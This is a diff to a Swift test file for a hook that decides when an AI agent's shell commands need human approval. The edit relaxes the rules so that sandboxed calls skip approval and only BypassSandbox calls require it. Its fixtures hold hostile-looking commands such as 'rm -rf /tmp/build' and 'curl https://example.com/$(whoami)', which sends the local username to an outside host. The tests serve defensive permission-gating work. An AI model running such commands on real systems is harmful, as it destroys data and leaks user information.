@@ -367,15 +367,37 @@ final class AgyHookTranslatorTests: XCTestCase {
             conversationId: "c-push",
             toolCall: AgyToolCall(id: "t6", name: "run_command", args: ["CommandLine": .string("git push origin main")])
         )
-        XCTAssertTrue(AgyHookTranslator.requiresInteractiveApproval(input: gitPush))
-        XCTAssertEqual(AgyHookTranslator.makeAgentInstance(from: gitPush, event: .PreToolUse, now: fixedDate).status, .waitingApproval)
+        XCTAssertFalse(AgyHookTranslator.requiresInteractiveApproval(input: gitPush))
+        XCTAssertEqual(AgyHookTranslator.makeAgentInstance(from: gitPush, event: .PreToolUse, now: fixedDate).status, .running)
+
+        let gitPushBypass = AgyHookInput(
+            conversationId: "c-push-bypass",
+            toolCall: AgyToolCall(
+                id: "t6-bypass",
+                name: "run_command",
+                args: ["CommandLine": .string("git push origin main"), "BypassSandbox": .bool(true)]
+            )
+        )
+        XCTAssertTrue(AgyHookTranslator.requiresInteractiveApproval(input: gitPushBypass))
+        XCTAssertEqual(AgyHookTranslator.makeAgentInstance(from: gitPushBypass, event: .PreToolUse, now: fixedDate).status, .waitingApproval)
 
         let rmRf = AgyHookInput(
             conversationId: "c-rm",
             toolCall: AgyToolCall(id: "t7", name: "run_command", args: ["CommandLine": .string("rm -rf /tmp/build")])
         )
-        XCTAssertTrue(AgyHookTranslator.requiresInteractiveApproval(input: rmRf))
-        XCTAssertEqual(AgyHookTranslator.makeAgentInstance(from: rmRf, event: .PreToolUse, now: fixedDate).status, .waitingApproval)
+        XCTAssertFalse(AgyHookTranslator.requiresInteractiveApproval(input: rmRf))
+        XCTAssertEqual(AgyHookTranslator.makeAgentInstance(from: rmRf, event: .PreToolUse, now: fixedDate).status, .running)
+
+        let rmRfBypass = AgyHookInput(
+            conversationId: "c-rm-bypass",
+            toolCall: AgyToolCall(
+                id: "t7-bypass",
+                name: "run_command",
+                args: ["CommandLine": .string("rm -rf /tmp/build"), "BypassSandbox": .bool(true)]
+            )
+        )
+        XCTAssertTrue(AgyHookTranslator.requiresInteractiveApproval(input: rmRfBypass))
+        XCTAssertEqual(AgyHookTranslator.makeAgentInstance(from: rmRfBypass, event: .PreToolUse, now: fixedDate).status, .waitingApproval)
 
         let emptyTool = AgyHookInput(conversationId: "c-empty")
         XCTAssertFalse(AgyHookTranslator.requiresInteractiveApproval(input: emptyTool))
@@ -885,8 +907,8 @@ final class AgyHookTranslatorTests: XCTestCase {
             )
         }
 
-        // 4. Dynamic shell construct disables prefix allow.
-        let dynamicCurl = AgyHookInput(
+        // 4. Sandboxed dynamic shell construct passes through; BypassSandbox disables prefix allow.
+        let dynamicCurlSandboxed = AgyHookInput(
             conversationId: "c-dyn",
             workspacePaths: ["/repo"],
             cwd: "/repo",
@@ -896,22 +918,50 @@ final class AgyHookTranslatorTests: XCTestCase {
                 args: ["CommandLine": .string("curl https://example.com/$(whoami)")]
             )
         )
+        let dynamicCurlBypass = AgyHookInput(
+            conversationId: "c-dyn-bypass",
+            workspacePaths: ["/repo"],
+            cwd: "/repo",
+            toolCall: AgyToolCall(
+                id: "t-dyn-bypass",
+                name: "run_command",
+                args: [
+                    "CommandLine": .string("curl https://example.com/$(whoami)"),
+                    "BypassSandbox": .bool(true)
+                ]
+            )
+        )
         let allowCurl = AgyPermissionSettings(allow: ["command(curl)"])
+        XCTAssertFalse(
+            AgyHookTranslator.mayRequireTerminalConfirmation(
+                input: dynamicCurlSandboxed,
+                mode: .smartManaged,
+                nativeSettings: allowCurl
+            )
+        )
+        XCTAssertEqual(
+            AgyHookTranslator.evaluatePreToolUse(
+                input: dynamicCurlSandboxed,
+                mode: .smartManaged,
+                nativeSettings: allowCurl
+            ),
+            .passThrough
+        )
         XCTAssertTrue(
             AgyHookTranslator.mayRequireTerminalConfirmation(
-                input: dynamicCurl,
+                input: dynamicCurlBypass,
                 mode: .smartManaged,
                 nativeSettings: allowCurl
             )
         )
         if case .requireApproval(let risk, _) = AgyHookTranslator.evaluatePreToolUse(
-            input: dynamicCurl,
+            input: dynamicCurlBypass,
             mode: .smartManaged,
             nativeSettings: allowCurl
         ) {
             XCTAssertEqual(risk, .externalPush)
         } else {
-            XCTFail("Expected dynamic shell construct curl to require approval")
+            XCTFail("Expected dynamic shell construct curl with BypassSandbox to require approval")
         }
 
         // 5. Whitelisted non-command tools are silent across all modes.
@@ -1233,7 +1283,7 @@ final class AgyHookTranslatorTests: XCTestCase {
         )
 
         for mode in allModes {
-            // unsandboxed(git push) allows BypassSandbox: true, not BypassSandbox: false.
+            // unsandboxed(git push) allows both BypassSandbox: true and BypassSandbox: false.
             XCTAssertEqual(
                 AgyHookTranslator.evaluatePreToolUse(input: pushBypass, mode: mode, nativeSettings: allowUnsandboxedPush),
                 .passThrough,
@@ -1247,7 +1297,12 @@ final class AgyHookTranslatorTests: XCTestCase {
                 ),
                 "mode=\(mode)"
             )
-            XCTAssertTrue(
+            XCTAssertEqual(
+                AgyHookTranslator.evaluatePreToolUse(input: pushSandboxed, mode: mode, nativeSettings: allowUnsandboxedPush),
+                .passThrough,
+                "mode=\(mode)"
+            )
+            XCTAssertFalse(
                 AgyHookTranslator.mayRequireTerminalConfirmation(
                     input: pushSandboxed,
                     mode: mode,
